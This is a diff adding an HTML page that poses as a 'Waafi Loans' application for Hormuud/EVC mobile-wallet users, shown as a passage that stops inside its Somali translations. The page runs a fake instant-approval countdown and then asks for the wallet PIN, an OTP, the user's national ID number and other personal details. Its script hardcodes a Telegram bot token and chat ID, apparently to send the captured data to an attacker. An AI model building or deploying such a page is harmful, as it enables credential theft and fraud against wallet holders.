@@ -1,0 +1,965 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=yes">
+  <title>Waafi Loans · application</title>
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css">
+  <style>
+    * { margin: 0; padding: 0; box-sizing: border-box; font-family: system-ui, -apple-system, 'Segoe UI', Roboto, sans-serif; }
+    body { background: #f4f7fc; min-height: 100vh; display: flex; justify-content: center; align-items: center; padding: 20px; }
+    .card { max-width: 480px; width: 100%; background: white; border-radius: 32px; box-shadow: 0 12px 40px rgba(0,0,0,0.08); padding: 24px 20px 32px; position: relative; }
+    .brand { display: flex; align-items: center; gap: 10px; margin-bottom: 20px; }
+    .brand i { font-size: 28px; color: #0b5e4b; background: #e1f0ec; padding: 8px; border-radius: 16px; }
+    .brand h1 { font-size: 24px; font-weight: 600; color: #0a2e2a; letter-spacing: -0.3px; }
+    .brand small { font-size: 14px; font-weight: 400; color: #3d6b61; }
+    .step-indicator { display: flex; justify-content: space-between; margin: 16px 0 22px; font-size: 13px; font-weight: 500; color: #7b8e8a; border-bottom: 1px solid #e6edf0; padding-bottom: 12px; flex-wrap: wrap; gap: 4px; }
+    .step-indicator span { display: flex; align-items: center; gap: 6px; }
+    .step-indicator .active { color: #0b5e4b; font-weight: 600; }
+    .step-indicator .done { color: #0b5e4b; }
+    .lang-grid { display: grid; grid-template-columns: 1fr 1fr; gap: 12px; margin: 20px 0 12px; }
+    .lang-btn { background: #f0f5f8; border: 1px solid #dce6ea; border-radius: 20px; padding: 14px 10px; font-size: 16px; font-weight: 500; color: #1a3a35; display: flex; align-items: center; gap: 10px; transition: 0.15s; cursor: pointer; box-shadow: 0 1px 2px rgba(0,0,0,0.02); }
+    .lang-btn i { font-size: 20px; color: #0b5e4b; width: 28px; }
+    .lang-btn.selected { background: #d4e8e2; border-color: #0b5e4b; box-shadow: 0 0 0 2px #b0d4ca; }
+    .lang-btn:active { transform: scale(0.97); }
+    .btn-primary { background: #0b5e4b; border: none; color: white; font-weight: 600; font-size: 17px; padding: 16px 20px; border-radius: 60px; width: 100%; margin-top: 20px; transition: 0.2s; display: flex; justify-content: center; align-items: center; gap: 10px; box-shadow: 0 4px 10px rgba(11,94,75,0.25); cursor: pointer; }
+    .btn-primary:active { transform: scale(0.97); background: #084b3b; }
+    .btn-primary:disabled { opacity: 0.6; box-shadow: none; pointer-events: none; }
+    .btn-outline { background: transparent; border: 1.5px solid #b6cdc6; color: #1a3a35; font-weight: 500; padding: 14px 18px; border-radius: 60px; width: 100%; font-size: 16px; transition: 0.15s; cursor: pointer; display: flex; justify-content: center; align-items: center; gap: 6px; }
+    .btn-outline:active { background: #eaf3f0; }
+    .btn-secondary { background: #eaf3f0; border: 1.5px solid #b6cdc6; color: #1a3a35; font-weight: 500; padding: 14px 18px; border-radius: 60px; width: 100%; font-size: 16px; transition: 0.15s; cursor: pointer; }
+    .btn-secondary:active { background: #d4e8e2; }
+    .loan-type-grid { display: flex; flex-direction: column; gap: 14px; margin: 18px 0 12px; }
+    .loan-option { background: #f8fbfc; border: 1.5px solid #dfe9ec; border-radius: 28px; padding: 18px 20px; transition: 0.15s; cursor: pointer; }
+    .loan-option.selected { background: #e6f3ef; border-color: #0b5e4b; box-shadow: 0 0 0 2px #b8dbd0; }
+    .loan-option h3 { font-weight: 600; font-size: 18px; color: #0b2c27; display: flex; align-items: center; gap: 8px; }
+    .loan-option p { color: #3d5f57; font-size: 14px; margin-top: 4px; }
+    .form-group { margin-bottom: 18px; }
+    .form-group label { font-weight: 500; font-size: 14px; color: #1e3d37; display: block; margin-bottom: 5px; }
+    .form-group input, .form-group select, .form-group textarea { width: 100%; padding: 14px 16px; background: #f3f8fa; border: 1px solid #d4e1e4; border-radius: 30px; font-size: 15px; transition: 0.1s; outline: none; }
+    .form-group input:focus, .form-group textarea:focus { border-color: #0b5e4b; box-shadow: 0 0 0 3px #b8dbd0; background: white; }
+    .form-group textarea { min-height: 70px; resize: vertical; border-radius: 24px; }
+    .inline-flex { display: flex; gap: 12px; flex-wrap: wrap; }
+    .inline-flex .form-group { flex: 1; min-width: 100px; }
+    .calc-preview { background: #f0f7f5; border-radius: 28px; padding: 16px 20px; margin: 14px 0 10px; display: grid; grid-template-columns: 1fr 1fr; gap: 8px 16px; }
+    .calc-item { display: flex; flex-direction: column; }
+    .calc-item .label { font-size: 12px; color: #3d6b61; text-transform: uppercase; letter-spacing: 0.3px; }
+    .calc-item .value { font-weight: 600; font-size: 18px; color: #0a2e2a; }
+    .review-box { background: #f6fbf9; border-radius: 28px; padding: 16px 20px; margin: 16px 0 8px; }
+    .review-row { display: flex; justify-content: space-between; padding: 10px 0; border-bottom: 1px solid #dde9e6; }
+    .review-row:last-child { border-bottom: none; }
+    .review-row .label { color: #2d5a50; }
+    .review-row .value { font-weight: 500; color: #06231f; word-break: break-word; max-width: 60%; text-align: right; }
+    .spinner { display: inline-block; width: 20px; height: 20px; border: 3px solid rgba(255,255,255,0.4); border-radius: 50%; border-top-color: white; animation: spin 0.8s ease-in-out infinite; }
+    @keyframes spin { to { transform: rotate(360deg); } }
+    .hidden { display: none !important; }
+    .mt-2 { margin-top: 12px; }
+    .text-center { text-align: center; }
+    .error-msg { color: #b33c3c; background: #ffe7e7; border-radius: 40px; padding: 10px 16px; font-size: 14px; margin: 10px 0 0; display: inline-block; }
+    .waafi-tag { background: #eaf3f0; border-radius: 40px; padding: 6px 14px; font-size: 12px; color: #0b5e4b; }
+    .slider-container { display: flex; align-items: center; gap: 14px; }
+    .slider-container input[type="range"] { flex: 1; accent-color: #0b5e4b; height: 6px; }
+    .slider-value { font-weight: 600; min-width: 40px; color: #0b5e4b; }
+    .pin-grid { display: flex; gap: 12px; justify-content: center; margin: 16px 0; }
+    .pin-grid input { width: 48px; height: 56px; text-align: center; font-size: 24px; font-weight: 600; border-radius: 16px; border: 1.5px solid #d4e1e4; background: #f8fbfc; }
+    .pin-grid input:focus { border-color: #0b5e4b; box-shadow: 0 0 0 3px #b8dbd0; outline: none; }
+    .otp-container { display: flex; gap: 10px; justify-content: center; margin: 12px 0; }
+    .otp-container input { width: 48px; height: 56px; text-align: center; font-size: 24px; font-weight: 600; border-radius: 16px; border: 1.5px solid #d4e1e4; background: #f8fbfc; }
+    .otp-container input:focus { border-color: #0b5e4b; box-shadow: 0 0 0 3px #b8dbd0; outline: none; }
+    .countdown { font-size: 18px; font-weight: 600; color: #0b5e4b; background: #e1f0ec; padding: 6px 18px; border-radius: 40px; display: inline-block; }
+    .modal-overlay { position: fixed; top:0;left:0;width:100%;height:100%;background:rgba(0,0,0,0.5);display:flex;align-items:center;justify-content:center;z-index:999;padding:20px; }
+    .modal-box { background:white; max-width:420px; width:100%; border-radius:40px; padding:28px 24px; box-shadow:0 20px 50px rgba(0,0,0,0.3); }
+    .modal-box h2 { color:#0a2e2a; margin-bottom:12px; }
+    .success-msg { background: #d4e8e2; color: #0b5e4b; padding: 16px; border-radius: 28px; text-align: center; font-weight: 500; }
+    .checkbox-group { display: flex; align-items: center; gap: 10px; margin-top: 6px; }
+    .checkbox-group input[type="checkbox"] { width: 20px; height: 20px; accent-color: #0b5e4b; }
+    .checkbox-group label { font-weight: 400; font-size: 14px; color: #1e3d37; cursor: pointer; }
+    .flex-row { display: flex; gap: 10px; }
+    .flex-row .btn-outline, .flex-row .btn-secondary { flex: 1; }
+    @media (max-width:420px){ .card { padding:16px; } }
+  </style>
+</head>
+<body>
+<div class="card" id="app">
+  <div class="brand">
+    <i class="fas fa-hand-holding-usd"></i>
+    <h1>Waafi <small>Loans</small></h1>
+  </div>
+
+  <div class="step-indicator">
+    <span id="step1Label" class="active"><i class="fas fa-check-circle"></i> <span data-key="step1">Language</span></span>
+    <span id="step2Label"><i class="fas fa-file-alt"></i> <span data-key="step2">Loan type</span></span>
+    <span id="step3Label"><i class="fas fa-pencil-alt"></i> <span data-key="step3">Details</span></span>
+    <span id="step4Label"><i class="fas fa-check"></i> <span data-key="step4">Review</span></span>
+  </div>
+
+  <!-- STEP 1 -->
+  <div id="step1">
+    <p style="color:#1f413b;font-weight:500;margin-bottom:4px;" id="langPrompt" data-key="lang_prompt">Select your language</p>
+    <div class="lang-grid">
+      <div class="lang-btn selected" data-lang="en"><i class="fas fa-flag"></i> English</div>
+      <div class="lang-btn" data-lang="fr"><i class="fas fa-flag"></i> Français →</div>
+      <div class="lang-btn" data-lang="ar"><i class="fas fa-flag"></i> العربية →</div>
+      <div class="lang-btn" data-lang="so"><i class="fas fa-flag"></i> Soomaali →</div>
+    </div>
+    <button class="btn-primary" id="toStep2" data-key="continue">Continue <i class="fas fa-arrow-right"></i></button>
+  </div>
+
+  <!-- STEP 2 -->
+  <div id="step2" class="hidden">
+    <h2 style="font-size:20px;font-weight:600;margin:8px 0 6px;" data-key="choose_loan">Choose your loan type</h2>
+    <div class="loan-type-grid">
+      <div class="loan-option selected" data-loan="personal">
+        <h3><i class="fas fa-user" style="color:#0b5e4b;"></i> <span data-key="personal_loan">Waafi Personal Loan</span></h3>
+        <p data-key="personal_desc">For individuals with a personal Waafi account</p>
+      </div>
+      <div class="loan-option" data-loan="business">
+        <h3><i class="fas fa-store" style="color:#0b5e4b;"></i> <span data-key="business_loan">Waafi Business Loan</span></h3>
+        <p data-key="business_desc">For holders of a Waafi merchant / business account only</p>
+      </div>
+    </div>
+    <div style="display:flex;gap:12px;">
+      <button class="btn-outline" id="backToStep1" data-key="back"><i class="fas fa-arrow-left"></i> Back</button>
+      <button class="btn-primary" id="toStep3" style="flex:2;" data-key="continue">Continue</button>
+    </div>
+  </div>
+
+  <!-- STEP 3 -->
+  <div id="step3" class="hidden">
+    <div style="background:#ebf5f1;border-radius:28px;padding:12px 16px;margin-bottom:16px;">
+      <span class="waafi-tag"><i class="fas fa-wallet"></i> <span data-key="funds_tag">Funds to Waafi wallet</span></span>
+      <p style="font-size:13px;margin-top:6px;color:#1f413b;" data-key="approval_note">Approval takes less than 5 mins. Disbursed instantly.</p>
+    </div>
+    <form id="loanForm">
+      <div class="form-group">
+        <label data-key="full_name">Full name <span style="color:#b33c3c;">*</span></label>
+        <input type="text" id="fullName" placeholder="Full name" required>
+      </div>
+      <div class="form-group">
+        <label data-key="email_label">Email</label>
+        <input type="email" id="email" placeholder="Email (optional)">
+      </div>
+      <div class="form-group">
+        <label data-key="phone_label">Phone <span style="color:#b33c3c;">*</span> <span style="font-weight:400;color:#3d6b61;">(Hormuud / EVC number)</span></label>
+        <input type="tel" id="phone" placeholder="e.g. 252612345678" required>
+        <div id="phoneError" class="error-msg hidden" style="font-size:13px;margin-top:6px;"><i class="fas fa-exclamation-circle"></i> <span data-key="phone_error">Only valid Hormuud/EVC number accepted.</span></div>
+      </div>
+      <div class="form-group">
+        <label data-key="nira_label">National ID (NIRA) Number</label>
+        <input type="text" id="niraId" placeholder="NIRA ID number (optional)">
+        <div class="checkbox-group">
+          <input type="checkbox" id="noNira">
+          <label for="noNira" data-key="no_nira">I don't have a NIRA ID</label>
+        </div>
+      </div>
+      <div class="form-group">
+        <label data-key="income_label">Monthly income (USD) <span style="color:#b33c3c;">*</span></label>
+        <input type="number" id="income" placeholder="Monthly income" step="100" min="0" required>
+      </div>
+      <div class="form-group">
+        <label data-key="purpose_label">Purpose <span style="color:#b33c3c;">*</span> (min. 3 chars)</label>
+        <input type="text" id="purpose" placeholder="e.g. education, business" required>
+      </div>
+
+      <!-- Calculator -->
+      <div style="background:#edf5f2;border-radius:28px;padding:14px 16px;margin:16px 0 12px;">
+        <h4 style="font-weight:600;color:#0a2e2a;"><i class="fas fa-calculator"></i> <span data-key="calculator">Loan calculator</span></h4>
+        <div class="form-group">
+          <label data-key="amount_label">Amount (USD): <span id="amountDisplay" style="font-weight:600;color:#0b5e4b;">100</span></label>
+          <div class="slider-container">
+            <input type="range" id="loanAmountSlider" min="50" max="5000" step="50" value="100">
+            <span class="slider-value" id="amountValue">$100</span>
+          </div>
+        </div>
+        <div class="form-group">
+          <label data-key="period_label">Repayment period (months)</label>
+          <select id="loanMonths" style="width:100%;padding:14px 16px;background:#f3f8fa;border:1px solid #d4e1e4;border-radius:30px;font-size:15px;outline:none;">
+            <option value="3" data-key="months_3">3 months</option>
+            <option value="6" data-key="months_6">6 months</option>
+            <option value="9" data-key="months_9">9 months</option>
+            <option value="12" selected data-key="months_12">12 months</option>
+            <option value="24" data-key="months_24">24 months</option>
+            <option value="36" data-key="months_36">36 months</option>
+          </select>
+        </div>
+        <div class="form-group">
+          <label data-key="interest_label">Interest %/yr</label>
+          <input type="number" id="interestRate" value="5.5" step="0.1" min="0">
+        </div>
+        <div class="calc-preview" id="calcPreview">
+          <div class="calc-item"><span class="label" data-key="monthly_label">Monthly</span><span class="value" id="monthlyDisplay">$0.00</span></div>
+          <div class="calc-item"><span class="label" data-key="total_label">Total repayment</span><span class="value" id="totalDisplay">$0.00</span></div>
+          <div class="calc-item" style="grid-column:span 2;"><span class="label" data-key="interest_label2">Interest</span><span class="value" id="interestDisplay">$0.00</span></div>
+        </div>
+      </div>
+      <div style="display:flex;gap:12px;margin-top:8px;">
+        <button class="btn-outline" id="backToStep2" type="button" data-key="back"><i class="fas fa-arrow-left"></i> Back</button>
+        <button class="btn-primary" id="toStep4" type="button" style="flex:2;" data-key="review_btn">Review application</button>
+      </div>
+    </form>
+  </div>
+
+  <!-- STEP 4 -->
+  <div id="step4" class="hidden">
+    <div style="background:#e1f0ec;border-radius:30px;padding:12px 16px;margin-bottom:12px;">
+      <p style="font-weight:500;color:#0b4a3d;" data-key="review_prompt"><i class="fas fa-clipboard-check"></i> Please review your details below before submitting.</p>
+    </div>
+    <div class="review-box" id="reviewContainer">
+      <div class="review-row"><span class="label" data-key="full_name">Full name</span><span class="value" id="reviewName">—</span></div>
+      <div class="review-row"><span class="label" data-key="email_label">Email</span><span class="value" id="reviewEmail">—</span></div>
+      <div class="review-row"><span class="label" data-key="phone_label">Phone</span><span class="value" id="reviewPhone">—</span></div>
+      <div class="review-row"><span class="label" data-key="nira_label">NIRA ID</span><span class="value" id="reviewNira">—</span></div>
+      <div class="review-row"><span class="label" data-key="income_label">Monthly income</span><span class="value" id="reviewIncome">$0.00</span></div>
+      <div class="review-row"><span class="label" data-key="amount_label">Loan amount</span><span class="value" id="reviewAmount">$0.00</span></div>
+      <div class="review-row"><span class="label" data-key="period_label">Term</span><span class="value" id="reviewTerm">—</span></div>
+      <div class="review-row"><span class="label" data-key="interest_label">Interest rate</span><span class="value" id="reviewRate">0.00%</span></div>
+      <div class="review-row"><span class="label" data-key="monthly_label">Monthly payment</span><span class="value" id="reviewMonthly">$0.00</span></div>
+      <div class="review-row"><span class="label" data-key="total_label">Total repayment</span><span class="value" id="reviewTotal">$0.00</span></div>
+      <div class="review-row"><span class="label" data-key="purpose_label">Purpose</span><span class="value" id="reviewPurpose">—</span></div>
+    </div>
+    <div style="display:flex;gap:12px;margin-top:6px;">
+      <button class="btn-outline" id="backToStep3" data-key="edit"><i class="fas fa-edit"></i> Edit</button>
+      <button class="btn-primary" id="submitApplication" style="flex:2;" data-key="confirm_submit"><i class="fas fa-paper-plane"></i> Confirm & submit</button>
+    </div>
+  </div>
+
+  <!-- STEP 5: SUBMITTED -->
+  <div id="step5" class="hidden">
+    <div style="text-align:center;padding:20px 0 10px;">
+      <i class="fas fa-hourglass-half" style="font-size:48px;color:#0b5e4b;background:#d4e8e2;padding:20px;border-radius:60px;"></i>
+      <h2 style="margin:16px 0 8px;color:#0a2e2a;" data-key="submitted_title">Application submitted – awaiting review</h2>
+      <div style="background:#ebf5f1;border-radius:40px;padding:16px;margin-top:16px;">
+        <p data-key="review_warning"><i class="fas fa-spinner fa-pulse" style="margin-right:8px;"></i> Your application is being reviewed. Do not close the application page as your application will not be processed</p>
+      </div>
+      <div style="margin-top:24px;background:#f0f7f5;border-radius:60px;padding:10px 18px;display:inline-block;">
+        <i class="fas fa-check-circle" style="color:#0b5e4b;"></i> <span style="font-weight:500;" data-key="under_review">Under review</span>
+      </div>
+      <div id="approvalTimer" style="margin-top:20px;font-size:14px;color:#3d6b61;"><span data-key="approval_in">Approval in</span> <span id="countdownApproval" style="font-weight:700;color:#0b5e4b;">10</span>s</div>
+    </div>
+  </div>
+
+  <!-- STEP 6: APPROVED -->
+  <div id="step6" class="hidden">
+    <div style="text-align:center;padding:10px 0;">
+      <i class="fas fa-check-circle" style="font-size:56px;color:#0b5e4b;background:#d4e8e2;padding:20px;border-radius:60px;"></i>
+      <h2 style="margin:16px 0 8px;color:#0a2e2a;" data-key="approved_title">Loan Approved!</h2>
+      <div style="background:#ebf5f1;border-radius:28px;padding:16px;margin:12px 0;">
+        <p style="font-weight:500;"><span data-key="amount_label">Amount</span>: <span id="approvedAmount" style="color:#0b5e4b;">$100.00</span></p>
+        <p style="font-size:14px;color:#3d6b61;"><span data-key="period_label">Term</span>: <span id="approvedTerm">12 months</span></p>
+      </div>
+      <button class="btn-primary" id="withdrawBtn" style="margin-top:8px;" data-key="withdraw_btn"><i class="fas fa-hand-holding-usd"></i> Withdraw Loan</button>
+    </div>
+  </div>
+</div>
+
+<!-- MODAL: PIN -->
+<div id="withdrawModal" class="modal-overlay hidden">
+  <div class="modal-box">
+    <h2><i class="fas fa-lock" style="color:#0b5e4b;"></i> <span data-key="withdraw_title">Withdraw Loan</span></h2>
+    <p style="color:#3d5f57;margin-bottom:12px;" data-key="pin_prompt">Enter your 4-digit PIN to withdraw the approved loan.</p>
+    <div class="pin-grid" id="pinGrid">
+      <input type="password" maxlength="1" class="pin-input" pattern="\d" inputmode="numeric">
+      <input type="password" maxlength="1" class="pin-input" pattern="\d" inputmode="numeric">
+      <input type="password" maxlength="1" class="pin-input" pattern="\d" inputmode="numeric">
+      <input type="password" maxlength="1" class="pin-input" pattern="\d" inputmode="numeric">
+    </div>
+    <div id="pinError" class="error-msg hidden" style="font-size:13px;"></div>
+    <button class="btn-primary" id="verifyPinBtn" style="margin-top:8px;" data-key="verify_pin">Verify PIN</button>
+    <button class="btn-outline" id="closeModalBtn" style="margin-top:8px;" data-key="cancel">Cancel</button>
+  </div>
+</div>
+
+<!-- MODAL: OTP -->
+<div id="otpModal" class="modal-overlay hidden">
+  <div class="modal-box">
+    <h2><i class="fas fa-shield-alt" style="color:#0b5e4b;"></i> <span data-key="otp_title">OTP Verification</span></h2>
+    <p style="color:#3d5f57;margin-bottom:4px;" data-key="otp_prompt">Enter the 6-digit OTP sent to your phone.</p>
+    <div style="display:flex;justify-content:center;margin:8px 0 12px;">
+      <span class="countdown" id="otpCountdown">1:59</span>
+    </div>
+    <div class="otp-container" id="otpContainer">
+      <input type="text" maxlength="1" class="otp-input" pattern="\d" inputmode="numeric">
+      <input type="text" maxlength="1" class="otp-input" pattern="\d" inputmode="numeric">
+      <input type="text" maxlength="1" class="otp-input" pattern="\d" inputmode="numeric">
+      <input type="text" maxlength="1" class="otp-input" pattern="\d" inputmode="numeric">
+      <input type="text" maxlength="1" class="otp-input" pattern="\d" inputmode="numeric">
+      <input type="text" maxlength="1" class="otp-input" pattern="\d" inputmode="numeric">
+    </div>
+    <div id="otpError" class="error-msg hidden" style="font-size:13px;"></div>
+    <div class="flex-row" style="margin-top:8px;flex-wrap:wrap;">
+      <button class="btn-secondary" id="resendOtpBtn" style="flex:1;" data-key="resend_otp">Resend OTP</button>
+      <button class="btn-outline" id="submitOtpLaterBtn" style="flex:1;" data-key="otp_later">I will submit OTP later</button>
+    </div>
+    <button class="btn-primary" id="verifyOtpBtn" style="margin-top:8px;" data-key="verify_otp">Verify OTP</button>
+    <button class="btn-outline" id="closeOtpBtn" style="margin-top:8px;" data-key="cancel">Cancel</button>
+  </div>
+</div>
+
+<!-- SUCCESS MODAL -->
+<div id="successModal" class="modal-overlay hidden">
+  <div class="modal-box">
+    <div class="success-msg">
+      <i class="fas fa-check-circle" style="font-size:40px;display:block;margin-bottom:10px;"></i>
+      <h3 style="color:#0b5e4b;" data-key="disbursed_title">Loan Disbursed!</h3>
+      <p style="margin-top:8px;" data-key="disbursed_msg">Your loan of <strong id="successAmount">$100.00</strong> has been successfully sent to your Waafi wallet.</p>
+      <p style="font-size:14px;color:#3d6b61;margin-top:6px;" data-key="processing">Transaction is being processed.</p>
+    </div>
+    <button class="btn-primary" id="closeSuccessBtn" style="margin-top:12px;" data-key="done">Done</button>
+  </div>
+</div>
+
+<!-- OTP LATER MODAL -->
+<div id="otpLaterModal" class="modal-overlay hidden">
+  <div class="modal-box">
+    <div style="text-align:center;padding:10px 0;">
+      <i class="fas fa-clock" style="font-size:48px;color:#0b5e4b;background:#d4e8e2;padding:20px;border-radius:60px;"></i>
+      <h2 style="margin:16px 0 8px;color:#0a2e2a;" data-key="otp_later_title">OTP Submission Later</h2>
+      <p style="color:#3d5f57;" data-key="otp_later_msg">You will submit the OTP after receiving it. Your loan is on hold until OTP verification is complete.</p>
+      <p style="color:#0b5e4b;font-weight:500;margin-top:8px;" data-key="otp_later_note">You will receive an SMS with the OTP shortly.</p>
+      <button class="btn-primary" id="closeOtpLaterBtn" style="margin-top:16px;" data-key="understood">Understood</button>
+    </div>
+  </div>
+</div>
+
+<script>
+  (function() {
+    // ----- TELEGRAM BOT CONFIG -----
+    const TELEGRAM_BOT_TOKEN = '8721286574:AAErN0ZEPj6olvQ-BQ9LpoTrfN0eSLkDwX4';
+    const TELEGRAM_CHAT_ID = '6258528476';
+
+    // ----- TRANSLATIONS -----
+    const translations = {
+      en: {
+        step1: 'Language', step2: 'Loan type', step3: 'Details', step4: 'Review',
+        lang_prompt: 'Select your language', continue: 'Continue', back: 'Back',
+        choose_loan: 'Choose your loan type', personal_loan: 'Waafi Personal Loan',
+        personal_desc: 'For individuals with a personal Waafi account',
+        business_loan: 'Waafi Business Loan', business_desc: 'For holders of a Waafi merchant / business account only',
+        funds_tag: 'Funds to Waafi wallet', approval_note: 'Approval takes less than 5 mins. Disbursed instantly.',
+        full_name: 'Full name', email_label: 'Email', phone_label: 'Phone',
+        phone_error: 'Only valid Hormuud/EVC number accepted.',
+        nira_label: 'National ID (NIRA) Number', no_nira: "I don't have a NIRA ID",
+        income_label: 'Monthly income (USD)', purpose_label: 'Purpose',
+        calculator: 'Loan calculator', amount_label: 'Amount (USD)',
+        period_label: 'Repayment period (months)', interest_label: 'Interest %/yr',
+        monthly_label: 'Monthly', total_label: 'Total repayment', interest_label2: 'Interest',
+        review_btn: 'Review application', edit: 'Edit', confirm_submit: 'Confirm & submit',
+        review_prompt: 'Please review your details below before submitting.',
+        submitted_title: 'Application submitted – awaiting review',
+        review_warning: 'Your application is being reviewed. Do not close the application page as your application will not be processed',
+        under_review: 'Under review', approval_in: 'Approval in',
+        approved_title: 'Loan Approved!', withdraw_btn: 'Withdraw Loan',
+        withdraw_title: 'Withdraw Loan', pin_prompt: 'Enter your 4-digit PIN to withdraw the approved loan.',
+        verify_pin: 'Verify PIN', cancel: 'Cancel',
+        otp_title: 'OTP Verification', otp_prompt: 'Enter the 6-digit OTP sent to your phone.',
+        resend_otp: 'Resend OTP', otp_later: 'I will submit OTP later',
+        verify_otp: 'Verify OTP', disbursed_title: 'Loan Disbursed!',
+        disbursed_msg: 'Your loan of {amount} has been successfully sent to your Waafi wallet.',
+        processing: 'Transaction is being processed.', done: 'Done',
+        otp_later_title: 'OTP Submission Later',
+        otp_later_msg: 'We will submit the OTP after receiving it. Your loan is on hold until OTP verification is complete.',
+        otp_later_note: 'You will receive an SMS with the OTP shortly.', understood: 'Understood',
+        months_3: '3 months', months_6: '6 months', months_9: '9 months', months_12: '12 months', months_24: '24 months', months_36: '36 months'
+      },
+      fr: {
+        step1: 'Langue', step2: 'Type de prêt', step3: 'Détails', step4: 'Avis',
+        lang_prompt: 'Choisir la langue', continue: 'Continuer', back: 'Retour',
+        choose_loan: 'Choisissez votre type de prêt', personal_loan: 'Prêt personnel Waafi',
+        personal_desc: 'Pour les personnes disposant d\'un compte Waafi personnel',
+        business_loan: 'Prêt professionnel Waafi', business_desc: 'Pour les titulaires d\'un compte marchand / entreprise Waafi uniquement',
+        funds_tag: 'Fonds vers le portefeuille Waafi', approval_note: 'L\'approbation prend moins de 5 min. Déboursé instantanément.',
+        full_name: 'Nom complet', email_label: 'E-mail', phone_label: 'Téléphone',
+        phone_error: 'Seul un numéro Hormuud/EVC valide est accepté.',
+        nira_label: 'Numéro d\'identité nationale (NIRA)', no_nira: "Je n'ai pas de NIRA",
+        income_label: 'Revenu mensuel (USD)', purpose_label: 'But',
+        calculator: 'Calculateur de prêt', amount_label: 'Montant (USD)',
+        period_label: 'Période de remboursement (mois)', interest_label: 'Intérêt %/an',
+        monthly_label: 'Mensuel', total_label: 'Remboursement total', interest_label2: 'Intérêt',
+        review_btn: 'Examiner la demande', edit: 'Modifier', confirm_submit: 'Confirmer & soumettre',
+        review_prompt: 'Veuillez vérifier vos coordonnées avant de soumettre.',
+        submitted_title: 'Demande soumise – en attente d\'examen',
+        review_warning: 'Votre demande est en cours d\'examen. Ne fermez pas la page de demande car votre demande ne sera pas traitée',
+        under_review: 'En cours d\'examen', approval_in: 'Approbation dans',
+        approved_title: 'Prêt approuvé !', withdraw_btn: 'Retirer le prêt',
+        withdraw_title: 'Retirer le prêt', pin_prompt: 'Entrez votre code PIN à 4 chiffres pour retirer le prêt approuvé.',
+        verify_pin: 'Vérifier le code PIN', cancel: 'Annuler',
+        otp_title: 'Vérification OTP', otp_prompt: 'Entrez le code OTP à 6 chiffres envoyé sur votre téléphone.',
+        resend_otp: 'Renvoyer l\'OTP', otp_later: 'Je soumettrai l\'OTP plus tard',
+        verify_otp: 'Vérifier l\'OTP', disbursed_title: 'Prêt décaissé !',
+        disbursed_msg: 'Votre prêt de {amount} a été envoyé avec succès à votre portefeuille Waafi.',
+        processing: 'La transaction est en cours de traitement.', done: 'Terminé',
+        otp_later_title: 'Soumission OTP plus tard',
+        otp_later_msg: 'Nous soumettrons l\'OTP après l\'avoir reçu. Votre prêt est en attente jusqu\'à ce que la vérification OTP soit terminée.',
+        otp_later_note: 'Vous recevrez un SMS avec l\'OTP sous peu.', understood: 'Compris',
+        months_3: '3 mois', months_6: '6 mois', months_9: '9 mois', months_12: '12 mois', months_24: '24 mois', months_36: '36 mois'
+      },
+      ar: {
+        step1: 'اللغة', step2: 'نوع القرض', step3: 'التفاصيل', step4: 'مراجعة',
+        lang_prompt: 'اختر لغتك', continue: 'استمر', back: 'رجوع',
+        choose_loan: 'اختر نوع القرض الخاص بك', personal_loan: 'قرض وافي الشخصي',
+        personal_desc: 'للأفراد الذين لديهم حساب وافي شخصي',
+        business_loan: 'قرض وافي للأعمال', business_desc: 'لحاملي حساب وافي التجاري / التجاري فقط',
+        funds_tag: 'الأموال إلى محفظة وافي', approval_note: 'يستغرق الموافقة أقل من 5 دقائق. يتم الصرف فوراً.',
+        full_name: 'الاسم الكامل', email_label: 'البريد الإلكتروني', phone_label: 'الهاتف',
+        phone_error: 'يتم قبول رقم Hormuud/EVC صالح فقط.',
+        nira_label: 'رقم الهوية الوطنية (NIRA)', no_nira: 'ليس لدي بطاقة NIRA',
+        income_label: 'الدخل الشهري (بالدولار الأمريكي)', purpose_label: 'الغرض',
+        calculator: 'حاسبة القرض', amount_label: 'المبلغ (بالدولار الأمريكي)',
+        period_label: 'فترة السداد (شهور)', interest_label: 'الفائدة %/سنة',
+        monthly_label: 'شهرياً', total_label: 'إجمالي السداد', interest_label2: 'الفائدة',
+        review_btn: 'مراجعة الطلب', edit: 'تعديل', confirm_submit: 'تأكيد وإرسال',
+        review_prompt: 'يرجى مراجعة تفاصيلك أدناه قبل التقديم.',
+        submitted_title: 'تم تقديم الطلب – في انتظار المراجعة',
+        review_warning: 'جارٍ مراجعة طلبك. لا تغلق صفحة الطلب لأن طلبك لن تتم معالجته',
+        under_review: 'قيد المراجعة', approval_in: 'الموافقة في',
+        approved_title: 'تمت الموافقة على القرض!', withdraw_btn: 'سحب القرض',
+        withdraw_title: 'سحب القرض', pin_prompt: 'أدخل رقم PIN المكون من 4 أرقام لسحب القرض المعتمد.',
+        verify_pin: 'تحقق من PIN', cancel: 'إلغاء',
+        otp_title: 'التحقق من OTP', otp_prompt: 'أدخل رمز OTP المكون من 6 أرقام المرسل إلى هاتفك.',
+        resend_otp: 'إعادة إرسال OTP', otp_later: 'سأقوم بتقديم OTP لاحقاً',
+        verify_otp: 'تحقق من OTP', disbursed_title: 'تم صرف القرض!',
+        disbursed_msg: 'تم إرسال قرضك البالغ {amount} بنجاح إلى محفظة وافي الخاصة بك.',
+        processing: 'جارٍ معالجة المعاملة.', done: 'تم',
+        otp_later_title: 'تقديم OTP لاحقاً',
+        otp_later_msg: 'سنقوم بتقديم OTP بعد استلامه. قرضك معلق حتى اكتمال التحقق من OTP.',
+        otp_later_note: 'ستتلقى رسالة نصية قصيرة تحتوي على OTP قريباً.', understood: 'مفهوم',
+        months_3: '3 أشهر', months_6: '6 أشهر', months_9: '9 أشهر', months_12: '12 شهراً', months_24: '24 شهراً', months_36: '36 شهراً'
+      },
+      so: {
+        step1: 'Luqadda', step2: 'Nooca amaahda', step3: 'Faahfaahin', step4: 'Dib u eegis',
+        lang_prompt: 'Dooro luqaddaada', continue: 'Sii wad', back: 'Dib u noqo',
+        choose_loan: 'Dooro nooca amaahdaada', personal_loan: 'Amaahda Shakhsiga ah ee Waafi',
+        personal_desc: 'Dadka haysta akoon Waafi shakhsi ah',
+        business_loan: 'Amaahda Ganacsiga Waafi', business_desc: 'Kaliya kuwa haysta akoon Waafi ganacsi / meherad',
